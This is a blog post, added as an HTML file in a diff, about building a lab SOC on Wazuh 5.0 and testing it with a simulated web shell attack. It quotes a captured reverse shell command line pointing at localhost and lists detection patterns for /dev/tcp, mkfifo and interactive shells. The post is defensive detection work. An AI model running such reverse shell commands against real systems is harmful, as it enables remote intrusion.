@@ -1,0 +1,170 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>One platform, full visibility: building a SOC on Wazuh 5.0 · SAMspl0it</title>
+<meta name="description" content="Inventory, hardening, vulnerability detection, custom rules and correlation, all in one open source platform, running in Docker on a laptop. Then a web shell attack to see what it catches.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Source+Serif+4:opsz,wght@8..60,400;8..60,600;8..60,700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../assets/style.css">
+</head>
+<body>
+<header class="bar">
+  <div class="bar-in">
+    <a class="brand" href="../">SAM<span class="dot">spl0it</span></a>
+    <nav><a href="../#posts">Posts</a><a href="../#projects">Projects</a></nav>
+    <span class="spacer"></span>
+    <a class="ghbtn" href="https://github.com/SAMsploit1">GitHub ↗</a>
+  </div>
+</header>
+
+<main>
+  <div class="kicker">SOC · Wazuh 5.0 · Docker</div>
+  <h1>One platform, full visibility: building a SOC on Wazuh 5.0</h1>
+  <p class="dek">Inventory, hardening, vulnerability detection, custom rules and correlation, all in one open source platform, running in Docker on a laptop. Then a web shell attack to see what it catches.</p>
+
+  <div class="byline">
+    <div class="avatar">S</div>
+    <div>
+      <div class="who">SAMspl0it</div>
+      <div class="meta"><time datetime="2026-12-27">2026-12-27</time> · 8 min read · tested on Wazuh 5.0.0</div>
+    </div>
+  </div>
+
+  <p>A security operations team needs to know what it runs, how well it is configured, what is vulnerable, and what is happening on it right now. Those answers often live in separate products. I wanted to see how far one open source platform gets on its own, so I built a small SOC on Wazuh 5.0.0 and attacked it.</p>
+  <p>There is no separate scanner, no separate inventory tool and no separate correlation engine in this lab. Wazuh does all of it, on one laptop, in Docker. The only other data source is <code>auditd</code>, which comes with Linux.</p>
+  <p>I built it in layers, because each one makes the next more useful:</p>
+  <ol>
+    <li><strong>See.</strong> Collect what the machines run and what they do.</li>
+    <li><strong>Harden.</strong> Measure configuration and vulnerabilities, fix them, measure again.</li>
+    <li><strong>Detect.</strong> Add rules for a specific attack, then link the steps together.</li>
+  </ol>
+  <p>Threat intelligence, active response and case management are the next two layers, and the next post.</p>
+
+  <h2>The lab</h2>
+  <p>Four containers run in a small Linux VM on a Mac: the Wazuh manager, indexer and dashboard, all 5.0.0, and one web server that is vulnerable on purpose. With the images already downloaded, the stack went from start to healthy in 46 seconds, and the containers use about 4 GB of memory.</p>
+  <p>Two Wazuh agents watch the target from different sides:</p>
+  <table>
+    <tr><th>Agent</th><th>Where it runs</th><th>What it adds</th></tr>
+    <tr><td><code>colima-wazuh-soc</code></td><td>The Docker host</td><td>Every command run on the host or inside the web container, new and changed web files, host inventory and hardening</td></tr>
+    <tr><td><code>web</code></td><td>Inside the web container</td><td>Apache access log, the container's own packages, vulnerabilities and configuration checks</td></tr>
+  </table>
+  <p>The host agent can see into the container because containers share the host's kernel, and <code>auditd</code> records what that kernel starts. Two audit rules cover it, one for 64-bit and one for 32-bit programs:</p>
+<pre><code>-a always,exit -F arch=b64 -S execve -S execveat -F euid=www-data -k web_exec_php
+-a always,exit -F arch=b32 -S execve -S execveat -F euid=www-data -k web_exec_php</code></pre>
+  <p class="note">The web server is exploitable by design. Every port in the lab is bound to localhost, and the target cannot reach the indexer. Do not run something like this on a network you care about.</p>
+
+  <h2>Layer 1: see</h2>
+  <p>The first thing Wazuh 5.0 gives you is a common shape for everything. The engine turns every event, whether from <code>auditd</code>, Apache or file monitoring, into the Wazuh Common Schema before it is stored. You search and write rules against the same field names, whatever the source.</p>
+  <p>The practical difference shows in one event. When a web shell runs a command, <code>auditd</code> writes the arguments as a hex string and the user as a number:</p>
+<pre><code>uid=33 ... a2="--" a3=62617368202D63202762617368202D69203E26202F6465762F7463702F...</code></pre>
+  <p>Wazuh stores this:</p>
+<pre><code>"process": {
+  "name": "sh",
+  "command_line": "sh -c -- bash -c 'bash -i &gt;&amp; /dev/tcp/127.0.0.1/9 0&gt;&amp;1'",
+  "working_directory": "/var/www/html/uploads"
+},
+"user": { "effective": { "name": "www-data" } }</code></pre>
+  <p>That is a reverse shell, started by the web server's account, from the upload folder. You can read it without decoding anything, and so can a rule.</p>
+  <p>The agents also build an inventory with no extra setup: 282 packages, 155 processes and 139 services on the host, and 186 packages in the web container, including Apache 2.4.72.</p>
+  <figure><img src="../assets/wazuh-soc/inventory.png" alt="Wazuh dashboard inventory showing packages of both agents" loading="lazy"><figcaption>Figure 1. The inventory of both agents, collected by Wazuh itself.</figcaption></figure>
+
+  <p>The standard content was already useful before I wrote a single rule. I injected <code>whoami</code> and <code>id</code> through the vulnerable page, and Wazuh raised &ldquo;Shell or interpreter started by a web server user&rdquo;, mapped to MITRE ATT&amp;CK T1505.003, Web Shell.</p>
+
+  <h2>Layer 2: harden</h2>
+  <p>The same agents check configuration against CIS benchmarks and match installed packages against known vulnerabilities. That gives you a starting score, a list of what to fix, and proof that the fix worked.</p>
+  <p>I updated the host, removed the old kernel, and applied ten groups of settings that the CIS results pointed to, including SSH, cron permissions, kernel network settings, unused protocols, logging and audit rules. Then I looked at the numbers again:</p>
+  <table>
+    <tr><th>Docker host</th><th>Before</th><th>After</th></tr>
+    <tr><td>CIS Ubuntu 24.04 checks passed</td><td>115 of 260 (44%)</td><td><strong>149 of 260 (57%)</strong></td></tr>
+    <tr><td>Vulnerability records</td><td>9,045</td><td><strong>1,312</strong></td></tr>
+    <tr><td>Critical records</td><td>261</td><td><strong>17</strong></td></tr>
+    <tr><td>Records outside the kernel</td><td>911</td><td><strong>0</strong></td></tr>
+  </table>
+  <p>A record is one CVE on one installed package, so a CVE that affects four packages counts four times. The 1,312 that remain all belong to the current kernel package. Some CIS checks stay failed on purpose, because Docker needs IP forwarding and the VM needs SSH forwarding. The benchmark shows the choice, and you decide.</p>
+  <figure><img src="../assets/wazuh-soc/cis.png" alt="CIS benchmark results in the Wazuh dashboard" loading="lazy"><figcaption>Figure 2. CIS results for the Docker host after hardening.</figcaption></figure>
+
+  <p>The agent inside the container matters here. A host agent sees the host's packages, not the ones in the image. With its own agent, the web server gets its own list: 73 records covering 31 distinct CVEs, and 62 of 139 applicable CIS Debian 13 checks passed. That is what the internet would be talking to, so that is the list to read first.</p>
+  <figure><img src="../assets/wazuh-soc/vulnerabilities.png" alt="Vulnerability detection for the web container" loading="lazy"><figcaption>Figure 3. Vulnerability detection for the web container.</figcaption></figure>
+
+
+  <h2>Layer 3: detect</h2>
+  <p>The standard rules flagged the shell. To follow the whole attack I added a set of rules I maintain for one question: <em>did a web application just turn into a shell?</em> It has 15 Sigma rules over process, file and web log events. I wrote about <a href="wazuh5-migration.html">moving them from Wazuh 4.x to 5.0</a> when 5.0 was a release candidate. On the final 5.0.0, all 26 test cases passed on the first deployment with no rule changes.</p>
+  <p>Rules in 5.0 are short because the events are already clean. This is the core of the reverse shell rule:</p>
+<pre><code>level: critical
+detection:
+  condition: web_exec and 1 of payload_*
+  web_exec:
+    wazuh.integration.name: auditd
+    event.action: started
+    rule.name: [web_exec_php, web_exec_node]
+  payload_redirect:
+    process.command_line|contains: ["/dev/tcp/", "/dev/udp/", "mkfifo "]
+  payload_interactive:
+    process.command_line|contains: ["sh -i", "bash -i"]</code></pre>
+  <p>Rules move through a draft, a test and a custom space, so you can replay test events against them before they go live. In the lab that found an overlap: <code>base64 -d</code> matched two rules at once. I narrowed one, added the case to the suite, and it now stands at 27 of 27.</p>
+
+  <h3>The attack</h3>
+  <p>The attack script does what an intruder would do with an open upload form. Every command is harmless, and the network steps only point at a closed port on localhost.</p>
+  <table>
+    <tr><th>Step</th><th>What Wazuh reported</th><th>Highest level</th></tr>
+    <tr><td>Look for existing web shells</td><td>Request with a command-style parameter, three times</td><td>Low</td></tr>
+    <tr><td>Upload a PHP file</td><td>New PHP script in the web folder</td><td>High</td></tr>
+    <tr><td>Run <code>id</code>, <code>whoami</code>, <code>hostname</code></td><td>Discovery command launched by the web server</td><td>High</td></tr>
+    <tr><td>Run a command hidden in base64</td><td>Base64-decoded command line</td><td>High</td></tr>
+    <tr><td>Fetch a file with <code>curl</code></td><td>Network or transfer tool launched by the web server</td><td>High</td></tr>
+    <tr><td>Open a reverse shell</td><td>Reverse shell launched by the web server</td><td><strong>Critical</strong></td></tr>
+  </table>
+  <p>Every step was reported. The run took 30 seconds and produced 42 findings: 2 critical, 17 high, 13 medium and 10 low. Of those, 31 came from the web-to-shell rules and 11 from Wazuh's standard content, which spotted the shells and the new file on its own.</p>
+  <figure><img src="../assets/wazuh-soc/findings.png" alt="Web-to-shell findings in Threat Hunting" loading="lazy"><figcaption>Figure 4. The attack in Threat Hunting, filtered to the web-to-shell rules.</figcaption></figure>
+
+  <figure><img src="../assets/wazuh-soc/critical.png" alt="The critical reverse shell finding with its fields" loading="lazy"><figcaption>Figure 5. The critical finding opened: full command line, user, folder and MITRE ATT&amp;CK mapping.</figcaption></figure>
+
+
+  <h3>Linking the steps</h3>
+  <p>A single <code>whoami</code> might be a curious administrator. A new PHP file followed by that same server running commands is an incident. Wazuh 5.0 stores findings as ordinary indexed documents, so a monitor in the built-in Alerting feature can query them and join them up. The lab has four, each running every minute:</p>
+  <table>
+    <tr><th>Correlation alert</th><th>What it links</th></tr>
+    <tr><td>One source probing web shell paths</td><td>Three or more suspicious URLs from one address</td></tr>
+    <tr><td>Web shell dropped, then executed</td><td>A new web code file, followed by a command on the same host</td></tr>
+    <tr><td>Interactive web shell</td><td>Three or more suspicious commands by the same web account</td></tr>
+    <tr><td>First time a web account runs this program</td><td>A program that account has not run on that host in the past seven days</td></tr>
+  </table>
+  <p>The second one checks the order of events. It fires only if the file appeared <em>before</em> the command ran, on the same host, within ten minutes.</p>
+  <figure><img src="../assets/wazuh-soc/alerts.png" alt="Four active correlation alerts in the Alerting page" loading="lazy"><figcaption>Figure 6. The four correlation alerts, active at the same time.</figcaption></figure>
+
+  <p>I recorded when each result became visible. The uploaded web shell was reported within 30 seconds, and the critical reverse shell finding within a minute of the command. All four correlation alerts were active two and a half minutes after the very first probe. By then an analyst can see what happened, on which host and under which account, without joining any logs by hand.</p>
+
+  <h3>Quiet when nothing is wrong</h3>
+  <p>Detection only helps if people keep reading it. I loaded the site 20 times, then uploaded and viewed an image, as a visitor would. That raised one low finding, &ldquo;File created&rdquo;, which is accurate. The vulnerable page itself was not part of that test, because it starts a shell every time it is used, and the rules rightly say so.</p>
+  <p>Restarting Docker did produce noise at first, since Docker edits firewall rules and network ports each time. Two audit exclusions fixed that, limited to changes that no logged-in user made. The trade-off is that firewall changes made by background services are not recorded either.</p>
+
+  <h2>Build it yourself</h2>
+  <ol>
+    <li><strong>Start with the official Docker files.</strong> Wazuh's single-node setup is the base of this lab. Give the indexer a 2 GB heap, as the documentation recommends.</li>
+    <li><strong>Put an agent on the Docker host and one in the container you care about.</strong> The first sees behaviour, the second sees packages and configuration.</li>
+    <li><strong>Read the CIS and vulnerability results before changing anything.</strong> Save the numbers. They are your before picture.</li>
+    <li><strong>Send real traffic and look at the events before writing a rule.</strong> The field names you need are right there.</li>
+    <li><strong>Allow about three minutes before judging a detection.</strong> Detectors run on a schedule, so a finding appears a little after the event.</li>
+  </ol>
+
+  <h2>Three layers, one platform</h2>
+  <p>At this point one dashboard answers four questions about the web server: what is installed on it, how well it is configured, which known vulnerabilities it carries, and whether someone is using it as a shell. All four use the same agents, the same schema and the same place to search. When the critical finding fires, the server's package list and CIS results are a click away in the same dashboard.</p>
+  <p>Next, the lab moves from detection to response: enriching findings with Wazuh's built-in threat intelligence, containing the attacker with active response, and closing the case without leaving the platform.</p>
+
+  <div class="cta">
+    <h3 class="sans">More from the lab</h3>
+    <p>The rules, correlation monitors and test suite are open source.</p>
+    <a class="ghbtn" href="https://github.com/SAMsploit1/shellcatch/tree/master/detections/web-to-shell/wazuh5">web-to-shell for Wazuh 5.0 ↗</a>
+  </div>
+</main>
+
+<footer>
+  <p>Written by <strong>SAMspl0it</strong> · <a href="../">more posts</a>.
+  Wazuh and the Wazuh logo are trademarks of Wazuh Inc.; this is an independent community project.</p>
+  <p class="ambassador-links"><a href="https://wazuh.com/?utm_source=ambassadors&amp;utm_medium=referral&amp;utm_campaign=ambassadors+program">Wazuh homepage</a> · <a href="https://wazuh.com/ambassadors-program/?utm_source=ambassadors&amp;utm_medium=referral&amp;utm_campaign=ambassadors+program">Wazuh Ambassadors program</a></p>
+</footer>
+</body>
+</html>
